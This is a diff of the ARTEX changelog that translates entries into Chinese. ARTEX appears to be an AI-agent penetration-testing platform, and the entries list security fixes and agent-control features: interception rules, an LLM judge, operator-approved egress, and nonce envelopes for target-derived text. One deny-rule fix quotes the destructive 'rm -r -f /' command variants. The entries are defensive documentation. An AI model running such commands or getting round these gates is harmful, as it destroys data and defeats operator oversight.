+- **工作区写入是无竞争的** (GHSA-3p3q)：`wsWrite`、`wsMkdir` 和 `wsUpload` 解析路径，然后写入该路径，因此用检查和写入之间的符号链接替换父项会转义工作区。他们现在通过 `os.OpenRoot` 在数据目录上创建、写入和重命名，每个组件都被验证为真实目录。
+- **沙箱清理证明在报告成功之前已删除** (GHSA-cqpr)：`Kill` 和 `Delete` 忽略了 Docker 传输和状态故障，因此工作线程或出口代理可以在 Pause/Delete 中幸存下来，同时控制平面清除其标识符并返回成功。容器和网络删除现在返回错误（404 算作证明不存在），`Kill` 仅在容器停止或不存在后才清除工作 ID，`Delete` 仅在证明每个资源消失后从捕获的状态中终止并取消发布任务，清理使用新的有界上下文而不是取消的请求，并且每个任务互斥体序列化并发清理。失败的清理会返回可重试的错误。
+- **公司出口在操作员批准时被冻结** (GHSA-4m9x)：已批准的 `kind='company'` 任务范围在运行时从实时 `company_scope` 和属性资产扩展，规划者的 `add_company_scope` 写入两者，因此一次批准后的范围写入扩大的沙箱出口，无需新的决策。迁移`0024_task_scope_egress.sql`添加`task_scope_egress`；当操作员批准公司并且 `taskSandboxRunInfo` 仅读取该快照时，域和 CIDR 就会具体化。现有的拨款将用当前库存回填，重新批准公司会刷新快照。
+- **DNS 丰富使用部署解析器** (GHSA-g68q)：丰富查询 `dnsx.DefaultResolvers`（Cloudflare、Google、Quad9、OpenDNS），无论配置的代理如何，都会在批准的出口路径之外发送目标主机名和计时。 `ARTEX_DNS_RESOLVERS` 选择解析器：unset 使用 `/etc/resolv.conf`，`off` 禁用丰富，列表限制它，并且没有可用的解析器保持丰富禁用而不是回退到公共解析器。
+- **模型客户端拒绝跨源重定向**（GHSA-77xh、GHSA-h7g8）：在没有显式重定向策略的情况下构建的模型客户端遵循任何 30x 并在新主机上重播正文和凭证标头。同源重定向仍然存在；每隔一个跃点都会作为最终响应返回。 GHCR 撰写文件也默认为已发布的 0.7.1 图像而不是 `latest`，Playwright 技能安装固定的 `@playwright/cli@0.1.22`，API-recon 技能针对其锁定文件使用 `npm ci --ignore-scripts`。基础镜像的摘要固定和 Norma 的框架内部强化仍在分叉中进行跟踪。
+- **LLM 连接测试通过模型 URL 防护** (GHSA-39w9)：`POST /api/llm/test` 接受任何 `base_url` 和代理，发出请求，并返回回复或提供程序错误文本，而 `/api/llm/models` 已受到防护。现在，两个 URL 均已验证，每个连接和重定向都会在拨号时重新检查，并且 `*_PROXY` 环境将被忽略。仅接受公共地址；通过将其精确的 `host:port` 添加到 `ARTEX_LLM_PRIVATE_ENDPOINTS` 来测试本地模型服务器，并且 SOCKS5 代理被拒绝，因为守卫无法看到它们后面的目的地。
+- **目标指纹通过固定的目标门拨号** (GHSA-589f)：指纹客户端使用 `http.DefaultTransport`，因此环境代理和新的 DNS 答案可以在预检查后到达私有或元数据地址。现在，它使用自己的传输方式，而不是 `*_PROXY` 环境，并通过门的固定拨号器进行拨号。
+- **0.0.0.0/8 不是公共地址** (GHSA-663x)：`ValidateExemptionHost` 和 `IsNonPublicAddr` 接受 `0.0.0.0/8`，因此 `0.0.0.1` 可以免除目标门或用作模型端点。该范围被拒绝。
+- **记录代理将主机保持在单独的上游连接上** (GHSA-q37j)：启用捕获后，对第二个主机的纯 HTTP 请求会重用第一个主机的上游连接，包括 Cookie 和授权标头。现在，对另一台主机的请求需要一个单独的客户端并拨打其自己的主机。
+- **`update_finding_report` 的范围为调用者的任务** (GHSA-ph8r)：该工具由节点 ID 编写和验证，没有所有权检查，因此持有它的任何代理都可以覆盖另一个参与的报告。现在，它拒绝属于另一个任务的发现，将继承的发现保留为只读，并且在没有任务上下文的情况下失败关闭。
+- **拦截规则到达延迟和 MCP 工具** (GHSA-f7fv)：挂钩仅看到 `ExecuteExtraTool`，因此以真实自定义或 MCP 工具为关键的拒绝或询问规则从未匹配。包装器输入被解包，并在内部调用上评估规则和持久性批准，保持两个决策中较严格的一个。
+- **自定义工具测试端点应用规则并编写审核** (GHSA-m27c)：它调度渲染的命令、脚本或 URL，而不评估拦截规则或记录决策。现在，它在即将运行的文本上运行内置规则和操作员规则，拒绝拒绝或未回答的询问，并记录决定。
+- **自定义脚本工具通过目标门**（GHSA-8g8c，脚本一半）：`runScriptTool` 仅运行状态检查，因此门控任务可以运行到达任何目的地的脚本。在解释器启动之前，脚本文本与命令经过相同的目标门。
+- **`config.json` 保持在 0600**（GHSA-8g8c，安装一半）：安装程序使用环境 umask 写入文件，并在权限收紧之前返回非 root 启动。安装程序会对其进行 chmod，并且启动路径会先将其收紧。
+- **`rm -rf` 规则匹配分隔标志** (GHSA-2crf)：内置规则要求在一个令牌中包含 `rf`，因此 `rm -r -f /`、`rm -R -f /` 和 `rm -f -r /` 通过。两种种子模式都接受组合和单独的标志，并且新的种子版本会重写现有安装上的旧模式，而无需触及操作员编辑的规则。
+- **任务范围读取需要操作员批准** (GHSA-53wc)：资产、公司和课程读取路径仍然遵循代理编写的 `task_scope` 行，因此规划器可以扩大其读取的内容。这些读取现在需要 `approved_by_operator`，就像沙箱出口一样；覆盖范围分类账仍然计算每一行。
+- **资产块规则与规范地址匹配**（GHSA-3vq4、GHSA-v6j2）：`exact_ip`、`exact_domain` 和 `fuzzy_ip` 比较原始字符串，因此扩展的 IPv6、尾随点或大写域无法打开。双方都被规范化以进行匹配和保存。
 
-- **The installer and the updater normalize a CRLF `.env`**: a Windows checkout writes the file with CRLF, so every value carried a trailing `
-`; compose then reported the required `ARTEX_RUNNER_TOKEN` as empty and the image build failed before anything started. Both scripts convert `.env` to LF first, and the token check ignores whitespace.
-- **Workspace reads, listings, downloads and deletes are anchored on the data directory** (hardening follow-up to GHSA-3p3q): the handlers resolved a path and then used it, so a parent swapped for a symlink after the check could redirect a read, a download or a delete. They now use `os.OpenRoot`, require every parent component to be a real directory, refuse a final symlink for reads and allow only the link itself for delete; `wsRead` opens once, rejects non-regular files (a planted FIFO blocked the handler) and reads through the size limit, and archive staging renames go through `os.Root` as well.
+- **安装程序和更新程序标准化 CRLF `.env`**：Windows 签出使用 CRLF 写入文件，因此每个值都带有尾随 `
+`; compose then reported the required `ARTEX_RUNNER_TOKEN` as empty and the image build failed before anything started. Both scripts convert `.env` 首先转换为 LF，并且令牌检查忽略空格。
+- **工作区读取、列表、下载和删除都锚定在数据目录上**（强化 GHSA-3p3q 的后续操作）：处理程序解析路径然后使用它，因此在检查后交换为符号链接的父级可以重定向读取、下载或删除。他们现在使用 `os.OpenRoot`，要求每个父组件都是一个真实的目录，拒绝用于读取的最终符号链接，并且只允许删除链接本身； `wsRead` 打开一次，拒绝非常规文件（植入的 FIFO 阻止了处理程序）并读取大小限制，存档暂存重命名也经过 `os.Root`。
 
-### Other changes since 0.6.0
+### 自 0.6.0 以来的其他更改
 
-The full commit list is in the compare view. The notable changes not already detailed above:
+完整的提交列表位于比较视图中。上面尚未详述的显着变化：
 
-- **Sessions and authentication**: sessions issued before a password change are rejected (#301); password-change guesses are rate-limited (#343).
-- **Interception and scope**: `insert_assets` is refused when the intercept rules cannot be loaded (#336); an allow is recorded only after the gate decides (#355); target pins stay name-only behind a proxy (#370); deny and ask argv rules match across compound commands (#377); always-allow is denied for git, cmake, ctest and cpack (#385); `ExecuteExtraTool` and `Monitor` are gated by default (#389).
-- **Workspace, network and execution boundaries**: `ask_operator` image paths are confined to the task directory (#337); workspace and skill paths are confined against symlink escapes (#372); the capture CA and index stay out of the workspace file API (#387); the model-list endpoint blocks SSRF (#390); agent execution is contained with the executor UID drop (#395); the optional DNS-driven egress allowlist is available as a compose overlay (#418).
-- **Traffic and evidence**: WebSocket and SSE messages are recorded and shown (#254, #255); an edited request can be replayed through the recording proxy (#258); rewrite rules apply in the capture proxy (#309); rewrite provenance is recorded on snapshots and archives (#392, #394, #399); HAR 1.2 import and export are available (#412); SOCKS5, transparent TCP, UDP recording and constrained tampering hooks are opt-in (#431, #432, #433, #434); `record_fact` ties evidence to recorded activity and captures (#441).
-- **Data and export**: formula cells are neutralized in the findings CSV export (#340); asset DSL length and parenthesis depth are bounded (#353); keyword-value and query DSN passwords are masked (#354); CR and LF are rejected in ingested methods and headers (#344).
-- **Third-party code and install**: acquiring third-party code can require explicit operator approval (#417); the runtime image adds more recon staples (#442); `install.sh` stops using get.docker.com on unsupported distributions such as Kali (#443).
+- **会话和身份验证**：拒绝更改密码之前发出的会话（#301）；密码更改猜测是有速率限制的 (#343)。
+- **拦截和范围**：当拦截规则无法加载时（#336），`insert_assets`被拒绝；仅在门决定后才记录允许（#355）；目标引脚仅在代理后面保留名称 (#370)；拒绝和询问 argv 规则在复合命令之间匹配 (#377)； git、cmake、ctest 和 cpack 的始终允许被拒绝 (#385)； `ExecuteExtraTool` 和 `Monitor` 默认情况下被门控 (#389)。
+- **工作空间、网络和执行边界**：`ask_operator` 图像路径仅限于任务目录 (#337)；工作空间和技能路径受到符号链接转义的限制（#372）；捕获 CA 和索引不在工作区文件 API (#387) 中；模型列表端点块 SSRF (#390)；代理执行包含在执行器 UID drop (#395) 中；可选的 DNS 驱动的出口允许列表可用作组合覆盖 (#418)。
+- **流量和证据**：记录并显示WebSocket和SSE消息（#254、#255）；可以通过录制代理 (#258) 重播已编辑的请求；重写规则适用于捕获代理 (#309)；重写来源记录在快照和存档上（#392、#394、#399）；可以使用 HAR 1.2 导入和导出 (#412)； SOCKS5、透明 TCP、UDP 记录和受限篡改挂钩是可选的（#431、#432、#433、#434）； `record_fact` 将证据与记录的活动和捕获联系起来 (#441)。
+- **数据和导出**：公式单元格在结果 CSV 导出 (#340) 中被中和；资产 DSL 长度和括号深度有界 (#353)；关键字值和查询 DSN 密码被屏蔽 (#354)； CR 和 LF 在摄取方法和标头中被拒绝 (#344)。
+- **第三方代码和安装**：获取第三方代码可能需要明确的运营商批准（#417）；运行时图像添加了更多侦察主食（#442）； `install.sh` 在不受支持的发行版（例如 Kali (#443)）上停止使用 get.docker.com。
 
 ## [0.7.0] - 2026-11-21
 
-Agent-driven traffic capture (SOCKS5, transparent TCP and raw UDP), operator tampering hooks with their admin panel, the agentic injection and proof hardening from the #124 audit, LLM context telemetry and the worker cache-prefix split, capture-proxy rewrite rules, HAR import and export, and a large security batch across the interception gate, sessions, logs, the workspace file API and the model endpoint probe.
+代理驱动的流量捕获（SOCKS5、透明TCP和原始UDP）、操作员通过管理面板篡改挂钩、#124审计的代理注入和证明强化、LLM上下文遥测和工作缓存前缀分割、捕获代理重写规则、HAR导入和导出以及跨拦截门、会话、日志的大型安全批次，工作区文件 API 和模型端点探针。
 
-### Added
+### 已添加
 
-- **Traffic > Hooks admin panel (P4.2 PR2)**: the Traffic page gains an operator-only Hooks tab for the constrained Go tampering hooks: list, create (always created disabled), edit, delete, toggle, version history with rollback, and a dry-run against a captured exchange or a synthetic input. A dry-run shows the mutated request or response, the fields the hook changed, and the per-line trace, with masked fields shown as their keyed HMAC. Binary and compressed bodies are flagged and skipped, bodies over 1 MiB are flagged, and the UI never renders hook or exchange text as HTML (#435).
-- **Concurrent multi-LLM worker rotation** (#270): a task can rotate several bound LLM profiles across its workers, with per-lane exhaustion tracked and shown on the task controls.
-- **Encrypted S3 archive storage** (#285, #318): an optional S3 backend stores task archives encrypted, connects with the existing archive lifecycle, and lets an interrupted archive job be recovered on the next start.
-- **Turkish and Simplified Chinese UI, optional Neon theme** (#346, #413, #401): the web console gains a translation layer with a Turkish and a Simplified Chinese locale, and an opt-in Neon theme preset in Settings.
-- **Readiness probe** (#363): `GET /api/ready` checks PostgreSQL and reports readiness separately from the health route.
-- **Operator console browser protections** (#349): the embedded console restricts framing to the same origin and keeps referrer information on the same origin.
-- **Target noise governor**: one shared egress governor paces ARTEX's own HTTP requests (WebFetch, the http custom tools and the enrich probe) against a noise profile (`off` by default, `quiet`, `balanced`, `aggressive`): a per-host token bucket with jitter, per-host and global in-flight caps, 429/503 backoff, GET deduplication with a short cache, and a configurable target User-Agent (`ARTEX_TARGET_USER_AGENT`). Off is a strict passthrough (#205).
-- **Low-and-slow prompt block**: when a noise profile is set, the planner, worker, main agent and chat prompts carry the per-host limits of the profile and the exact rate or delay flags for nmap, nuclei, httpx, katana, ffuf, dalfox and sqlmap; with the profile off the prompts are unchanged (#212).
-- **Noise profile at runtime**: System settings has a **Target noise** card. It sets the profile (`off`, `quiet`, `balanced`, `aggressive`) through the `noise_profile` setting, which takes precedence over `ARTEX_NOISE_PROFILE`. The change applies to the next WebFetch, http custom tool and enrich request, and to the next agent prompt, without a restart. The card also shows the per-host counters, which `GET /api/settings/noise` returns (#233).
-- **Bash requests paced through the capture proxy**: with traffic capture on, the Bash proxy URL carries a marker userinfo. The recording proxy paces each request of a marked connection by the noise profile's per-host rate and jitter, and counts it, before it goes upstream. This applies inside CONNECT tunnels too. WebFetch, the http custom tools and enrich keep the unmarked URL and are not paced twice. The proxy now drops `Proxy-Authorization` from every request it forwards or records. This is best effort: only clients that honour the proxy are covered, with capture on (#234).
-- **Hierarchical budgets**, off by default: a task budget and a per-intent budget take the minimum of their own budget and the parent's remaining budget above the wrap-up reserve, planner calls count inside the task, and reaching the reserve forces a wrap-up (#206).
-- **Coverage ledger**: the worker records what it examined, ruled out or left open for each surface and risk class with `record_coverage`; gaps, unexamined classes and completeness appear in the planner context, `GET /api/tasks/{id}/coverage`, the coverage card and the Markdown report (#207).
-- **Closed-question judge**: the LLM fallback judge answers eight fixed questions that the code owns and the code takes the decision; every failure now leads to ask instead of allow, and the previous behaviour stays available as `llm_judge_mode = freeform` (#208).
-- **argv interception rules**: a new `match_type = argv` matches the parsed prefix of a Bash command exactly, and a pending Bash approval can create such a rule in one click; a code-owned denylist refuses programs where a prefix would allow arbitrary code (#210, #211).
-- **Scanner output ingestion**: `ingest_scan_output` parses nmap XML, nuclei JSONL, httpx JSONL and ffuf JSON, and writes assets and facts deterministically, so the model never reads the raw output (#214, #215).
-- **bbot ingestion**: a typed parser splits bbot JSONL events by `scope_distance`, only in-scope events go through `insert_assets`, and `ingest_bbot` reads the file line by line with a 64 KiB cap (#199, #200).
-- **Tool RAG**, off by default: when the bound tool list of an agent is large, only the subset relevant to the current intent is injected, as a projection that never adds or edits a tool (`ARTEX_TOOL_RAG`) (#204).
-- **Fact provenance**: `record_fact` takes a closed `source` enum (default `inference`) and every fact carries the server-set `origin`, both shown in `recent_facts`, `list_facts` and `expand_digest` (#194).
-- **Per-message nonce envelope**: agent- and target-derived fields reach the planner and worker user messages inside a code-owned data envelope with a random nonce per message; operator input stays outside it (#195).
-- **Intercept risk score and batch approval**: a deterministic risk score (low, medium, high) is shown on each pending approval, and up to 100 pending decisions can be settled in one call, each through the existing single-decision path (#232).
-- **`ask_operator` target warning**: a request whose question names a host or URL outside the goal targets is tagged as containing target-derived text (#197).
-- **Opt-in update banner**: `ARTEX_UPDATE_CHECK` makes the backend check the latest GitHub release at most once per 24 hours and the UI show a banner; off by default (#202).
-- **Release provenance**: release archives carry GitHub build provenance attestations and a CycloneDX SBOM (`gh attestation verify <zip> --repo BaaRai/ARTEX`); release notes are the matching `CHANGELOG.md` section (#219, #201).
-- **Opt-in constrained Go tampering hooks — backend, API & trace (P4.2 PR1)**: opt-in behind `ARTEX_TAMPER_HOOKS_ENABLED=1` (off by default; flag off loads zero hooks and keeps the no-hook baseline unchanged). Adds a small, deterministic, zero-dependency Go-subset evaluator (`traffic/hookvm`, parsed via `go/parser` with sorted map iteration, hard 100k step / 25 ms per-hook / 100 ms per-phase / 4 MiB memory bounds, and AST rejection of FS/network/exec/env/time/rand/goroutine/channel/defer/goto/global-var/pointer/switch constructs). Operator-only hooks (never an agent tool) are stored sealed at rest in `traffic_tamper_hooks` and `traffic_tamper_hook_versions` (migration `0011_traffic_tamper_hooks.sql`), managed via `/api/traffic/hooks*` (CRUD, toggle, version history, rollback, dry-run), prefiltered with `traffic/rewrite` matchers, executed after declarative rewrite rules per phase (fail-open only in 0.7; binary/compressed/>1 MiB bodies skipped; tainted sensitive fields stay HMAC-masked), and traced in SQLite `exchange_rewrites` (`source_kind`, `hook_id`, `hook_version`). See `docs/traffic-tamper-hooks.md`.
-- **Opt-in SOCKS5 UDP ASSOCIATE & raw UDP recording (P4.1c)**: when traffic capture is enabled, setting `ARTEX_SOCKS5_UDP_ENABLED=1` enables RFC 1928 `UDP ASSOCIATE` (`0x03`, IPv4 first) on the SOCKS5 listener (off by default: with flags off no listener starts; with SOCKS5 TCP on and UDP off, `UDP ASSOCIATE` returns `0x07` and no UDP socket is opened). Enforces per-datagram destination policy before forwarding using the existing target gate (`intercept.Interceptor.ResolveUDP4` / `intercept.PinnedUDP4Resolver`) and egress governor (`egress.Do`), dropping denied datagrams without passthrough; bounds associations (`UDPMaxDatagrams`, `UDPMaxBytes`, `UDPIdleTimeout`) and tears them down with the TCP control connection; drops `FRAG != 0` with no fragmentation reassembly; and records each forwarded datagram individually in SQLite `raw_udp_datagrams` with capped previews and atomic `_blobs` refs without writing HTTP `exchanges` rows or PG migrations. Transparent UDP (`IP_RECVORIGDSTADDR`) is deferred to C2. See `docs/traffic-socks5-udp.md`.
-- **Opt-in Linux transparent TCP inbound & raw TCP recording (P4.1b)**: on Linux when traffic capture is enabled, setting `ARTEX_TRANSPARENT_TCP_ENABLED=1` (loopback `127.0.0.1:1081` by default) or `ARTEX_TRANSPARENT_TCP_ADDR=<ipv4:port>` starts an IPv4 transparent TCP listener fed by operator-managed `iptables`/`nftables` `REDIRECT` rules (off by default; ARTEX never touches the host firewall; root/`CAP_NET_ADMIN` is required only for the operator's redirect rules; IPv6 is not covered). Recovers original IPv4 destinations via `SO_ORIGINAL_DST` with self-redirect loop protection, reuses the P4.1a target gate (`intercept.Interceptor.DialSOCKS5`), egress governor (`egress.Do`), half-close relay bounds, and SQLite `raw_tcp_streams` store (atomic `_blobs` spill, no HTTP `exchanges` row, no PostgreSQL migration). See `docs/traffic-transparent.md`.
-- **Opt-in SOCKS5 inbound proxy & raw TCP recording (P4.1a)**: when traffic capture is enabled, setting `ARTEX_SOCKS5_ENABLED=1` (loopback `127.0.0.1:1080` by default) or `ARTEX_SOCKS5_ADDR=<addr>` starts an RFC 1928 SOCKS5 `CONNECT` listener alongside the HTTP recording proxy (off by default; HTTP proxy and agent proxy env vars are unchanged; listener does not start if traffic recording is disabled). Accepts loopback no-auth and RFC 1929 username/password without verifying credentials (carrying `artex-pace` in the username; binding to a non-loopback address therefore exposes an unauthenticated proxy, though the target gate and governor still apply), rejects `BIND`/`UDP ASSOCIATE` with `0x07`, enforces the existing target gate (`intercept.Interceptor.DialSOCKS5` / `intercept.PinnedDialer`) and egress governor (`egress.Do`) before dialing, relays half-close-aware TCP with concurrency/byte/idle/handshake bounds, and records one row per connection in SQLite `raw_tcp_streams` with capped directional previews and atomic (temp+rename) `_blobs` refs without writing HTTP `exchanges` rows. See `docs/traffic-socks5.md`.
-- **Opt-in worker cache-prefix split (P3.5 Phase C)**: setting `ARTEX_CACHE_PREFIX=1` (off by default) splits the `worker` system prompt at `DynamicBoundary = 1` into a sibling-shareable static prefix (`body + untrustedContentTail + workerTrafficBlock`) and a per-intent dynamic suffix (`workerArtifactSpec(runDir)` through `<available-deferred-tools>`) without reordering sections or altering the visible joined prompt text. Planner, mainagent, chat, and goals are unchanged; custom worker prompts referencing `{{.Now}}` remain volatile in the static segment. See `docs/context-telemetry.md`.
-- **Opt-in LLM context size telemetry (P3.5 Phase A)**: setting `ARTEX_CONTEXT_TELEMETRY=1` (off by default) records per-call request section byte sizes (`system_static`/`system_dynamic` split at `DynamicBoundary`, serialized `tools`, `messages` by role, `tool_result` subset, and `last_message_bytes`), tool/message counts, and token/cache usage in the new `llm_context` table (migration `0009_llm_context.sql`), with zero prompt/behavior change and zero content stored, independent of `llm_record`. `GET /api/llm/context/summary` aggregates input percentiles (`p50`/`p90`/`p99`), pro-rata section shares over real `input_tokens`, `cache_read/input` ratios by `(worker, model)`, and top tasks. See `docs/context-telemetry.md`.
-- **HAR 1.2 traffic import and export**: `POST /api/traffic/import/har` imports raw HAR 1.2 JSON captures (up to 32 MiB / 2,000 entries / 32 MiB decoded bodies) with deterministic `har-<sha256>` IDs (and `_artexExchangeId` preservation for ARTEX exports so distinct same-second exchanges round-trip without collapsing), base64 decoding, `postData.params` and `cookies` array fallbacks, URL userinfo stripping, blob spilling above 256 KiB, and full-text indexing, without applying capture rewrite rules (`exchange_rewrites` stays empty); per-entry errors are reported alongside `imported`/`skipped`/`failed` counts. `GET /api/traffic/export/har` exports filtered traffic (reusing the `GET /api/traffic` filters) as a compliant HAR 1.2 document (with explicit unknown placeholders for unrecorded timings and header sizes) in stable `(ts, id)` order, encoding UTF-8 bodies as text and binary bodies as base64, capped at 1,000 entries / 20 MiB raw headers+bodies (31 MiB JSON backstop, guaranteed under the 32 MiB import limit) with explicit truncation reporting via `X-ARTEX-HAR-*` headers and `_truncated`/`_truncatedReason`/`_totalMatched` fields. The Traffic page adds **Import HAR** and **Export HAR** controls. See `docs/traffic-har.md`.
-- **Capture-proxy rewrite rules, storage and API**: `GET`, `POST`, `PUT` and `DELETE /api/traffic/rewrite-rules` and `POST /api/traffic/rewrite-rules/{id}/toggle` manage rules that match a request or a response (method, host, URL, headers, body, status) and describe a rewrite (method, path and query, headers, body, status). Rules are validated on save, limited to 100 of which 50 enabled, created disabled, and stored in the new table `traffic_rewrite_rules` (migration `0005_traffic_rewrite_rules.sql`) with `matchers` and `actions` encrypted at rest. The value of an action marked `sensitive` is never returned, and an update sent without it keeps the stored one. The server compiles the enabled rules at startup and after every change and hands the snapshot to the proxy. The proxy applies them from the next entry. See `docs/traffic-rewrite-rules.md`.
-- **Capture-proxy rewrite rules applied**: the capture proxy applies enabled rules to each HTTP request before it is sent to the target and to each response before it reaches the client. Each action that ran is recorded in the new table `exchange_rewrites` in the same transaction as the exchange, `traffic_get` shows a `REWRITTEN` line, and `traffic_search` never finds a value a rule wrote. SSE status and headers are rewritten at the start of the stream. **WebSocket handshakes are not rewritten**: the capture library runs its hook after the upgrade, so the status and headers cannot be changed, and frames pass unchanged. **Responses of 5 MiB or more** are forwarded unchanged and not recorded in full, because the library does not call the response hook for them. Snapshots of original requests are capped at 1024 entries and 64 MiB. Replays (`POST /api/traffic/replay`) bypass capture rewrite rules by default via an internal `X-ARTEX-Replay-Nonce` header stripped unconditionally by the proxy, and apply the rules when opted in with `apply_rules: true` (the **Apply capture rewrite rules** checkbox in the Replay panel). `GET /api/traffic` exposes the proxy's `rewrite` counters (`large_responses`, `capacity_refusals`, `tombstone_drops`, `conversions`, `sweeps`), flags each exchange row with `rewritten`, and filters with `rewritten=all|rewritten|original` (also accepting `true`/`false`), surfaced with a filter control and row badge on the Traffic page. Traffic archives export version 2 with per-exchange `rewritten` and sorted distinct applied `rewrite_rule_ids` while remaining deterministic and backward-compatible with version 1 archives. The rule-management web UI comes later.
-- **Bulk finding status** (#298): select findings in the findings table and apply one disposition to all of them, up to 500 per call, in one transaction; each row still goes through the single-decision notification semantics and the change is mirrored onto its exploration node (#289).
-- **Stream message direction filter** (#379): `GET /api/traffic/stream` and the `traffic_messages` agent tool take an optional `direction` (`c2s` or `s2c`) that lists only one side of a WebSocket or SSE conversation. `total` and `offset` apply to the filtered list, each row keeps its `seq` in the whole stream, and the `meta` row (messages dropped past the recorder limits) stays in a filtered page. Any other value is a 400 (API) or a tool error.
-- **Traffic replay** (#266): replay a recorded request from the traffic detail with its method, URL, headers and stored body; replay is disabled when only the body preview is loaded.
-- **Finding proof strength in reports** (#268): the Markdown report and the export show each finding's proof strength next to its verification status.
-- **Opt-in Keenable web search backend** (#295): the search tool gains Keenable alongside Brave and Tavily; the key is stored encrypted and can be cleared independently.
-- **Durable activity outbox** (#300): activity rows that cannot be stored are written to the new `activity_outbox` table (migration `0006_activity_outbox.sql`) and replayed once on the next start. The server stops admitting new work before the drain, and a shutdown cancel leaves an in-flight intent claim running so the next start can reset it to open instead of recording it as done or blocked.
-- **LLM model search** (#284): the System → LLM model picker can search the model list, and the API-key field opts out of password-manager autofill.
-- **Finding report state** (#308): findings carry a `report_state` (`none`, `submitted`, `accepted`, `rejected`, `duplicate`) for what was sent to a bug bounty program, separate from the triage status; the bulk update accepts both fields, and restoring an older archive fills `none` (migration `0007_finding_report_state.sql`).
+- **流量 > Hooks 管理面板 (P4.2 PR2)**：流量页面获得了一个仅限操作员使用的 Hooks 选项卡，用于受限的 Go 篡改挂钩：列出、创建（始终禁用创建）、编辑、删除、切换、带回滚的版本历史记录以及针对捕获的交换或合成输入的试运行。空运行显示变异的请求或响应、挂钩更改的字段以及每行跟踪，其中屏蔽字段显示为其键控 HMAC。二进制和压缩正文会被标记和跳过，超过 1 MiB 的正文会被标记，并且 UI 不会将挂钩或交换文本呈现为 HTML (#435)。
+- **并发多 LLM 工作线程轮换** (#270)：任务可以在其工作线程中轮换多个绑定的 LLM 配置文件，并跟踪每个通道的耗尽情况并将其显示在任务控件上。
+- **加密 S3 存档存储**（#285、#318）：可选的 S3 后端加密存储任务存档，与现有存档生命周期连接，并允许在下次启动时恢复中断的存档作业。
+- **土耳其语和简体中文 UI，可选霓虹灯主题**（#346、#413、#401）：Web 控制台获得带有土耳其语和简体中文区域设置的翻译层，以及设置中预设的可选霓虹灯主题。
+- **就绪探针** (#363)：`GET /api/ready` 检查 PostgreSQL 并独立于运行状况路由报告就绪情况。
+- **操作员控制台浏览器保护** (#349)：嵌入式控制台将帧限制为同一来源，并将引荐来源网址信息保留在同一来源。
+- **目标噪声调控器**：一个共享出口调控器根据噪声配置文件（默认情况下为 `off`，`quiet`、`balanced`、`aggressive`）调节 ARTEX 自己的 HTTP 请求（WebFetch、http 自定义工具和丰富探针）：每个主机令牌桶，具有抖动、每个主机和全局运行中上限，429/503退避、带短缓存的 GET 重复数据删除以及可配置的目标用户代理 (`ARTEX_TARGET_USER_AGENT`)。 Off 是严格直通 (#205)。
+- **低而慢的提示块**：设置噪音配置文件时，计划程序、工作程序、主代理和聊天提示会携带配置文件的每个主机限制以及 nmap、nuclei、httpx、katana、ffuf、dalfox 和 sqlmap 的确切速率或延迟标志；关闭配置文件后，提示保持不变 (#212)。
+- **运行时的噪声配置文件**：系统设置有一个**目标噪声**卡。它通过 `noise_profile` 设置来设置配置文件（`off`、`quiet`、`balanced`、`aggressive`），该设置优先于 `ARTEX_NOISE_PROFILE`。该更改适用于下一个 WebFetch、http 自定义工具和丰富请求，以及下一个代理提示，无需重新启动。该卡还显示每个主机的计数器，`GET /api/settings/noise` 返回 (#233)。
+- **Bash 请求通过捕获代理进行调整**：打开流量捕获后，Bash 代理 URL 会携带标记用户信息。记录代理根据噪声配置文件的每主机速率和抖动来调整标记连接的每个请求，并在其上行之前对其进行计数。这也适用于 CONNECT 隧道内部。 WebFetch、http 自定义工具和丰富内容保留了未标记的 URL，并且不会两次同步。代理现在从它转发或记录的每个请求中删除 `Proxy-Authorization`。这是尽力而为：仅覆盖尊重代理的客户端，并在 (#234) 上进行捕获。
+- **分层预算**，默认关闭：任务预算和按意图预算取其自身预算和父级剩余预算中高于总结储备的最小值，规划器在任务内调用计数，并达到储备强制总结 (#206)。
+- **覆盖范围分类账**：工作人员使用 `record_coverage` 记录每个表面和风险等级的检查、排除或保留的内容；差距、未经检查的类别和完整性出现在规划器上下文、`GET /api/tasks/{id}/coverage`、覆盖卡和 Markdown 报告 (#207) 中。
+- **封闭式问题法官**：LLM 后备法官回答代码拥有的八个固定问题，并由代码做出决定；现在，每次失败都会导致询问而不是允许，并且之前的行为仍然可用，如 `llm_judge_mode = freeform` (#208)。
+- **argv拦截规则**：新的`match_type = argv`与Bash命令的解析前缀完全匹配，待处理的Bash批准可以一键创建这样的规则；代码拥有的拒绝列表会拒绝前缀允许任意代码（#210、#211）的程序。
+- **扫描仪输出摄取**：`ingest_scan_output` 解析 nmap XML、nuclei JSONL、httpx JSONL 和 ffuf JSON，并确定性地写入资产和事实，因此模型永远不会读取原始输出（#214、#215）。
+- **bbot 摄取**：类型化解析器将 bbot JSONL 事件按 `scope_distance` 拆分，只有范围内的事件经过 `insert_assets`，`ingest_bbot` 逐行读取文件，上限为 64 KiB（#199、#200）。
+- **工具RAG**，默认关闭：当代理的绑定工具列表很大时，仅注入与当前意图相关的子集，作为从不添加或编辑工具的投影（`ARTEX_TOOL_RAG`）（#204）。
+- **事实来源**：`record_fact` 采用封闭的 `source` 枚举（默认 `inference`），每个事实都带有服务器集 `origin`，均显示在 `recent_facts`、`list_facts` 和 `expand_digest` (#194) 中。
+- **每消息随机数信封**：代理和目标派生字段到达代码拥有的数据信封内的规划器和工作人员用户消息，每个消息具有随机数；操作员输入保留在其外部（#195）。
+- **拦截风险评分和批量批准**：每个待批准的批准都会显示确定性风险评分（低、中、高），一次调用最多可以解决 100 个待处理决策，每个决策都通过现有的单决策路径 (#232)。
+- **`ask_operator` 目标警告**：其问题在目标目标之外指定主机或 URL 的请求将被标记为包含目标派生文本 (#197)。
+- **选择加入更新横幅**：`ARTEX_UPDATE_CHECK` 使后端每 24 小时最多检查一次最新的 GitHub 版本，并且 UI 显示横幅；默认关闭 (#202)。
+- **发布来源**：发布档案带有 GitHub 构建来源证明和 CycloneDX SBOM (`gh attestation verify <zip> --repo BaaRai/ARTEX`)；发行说明是匹配的 `CHANGELOG.md` 部分（#219、#201）。
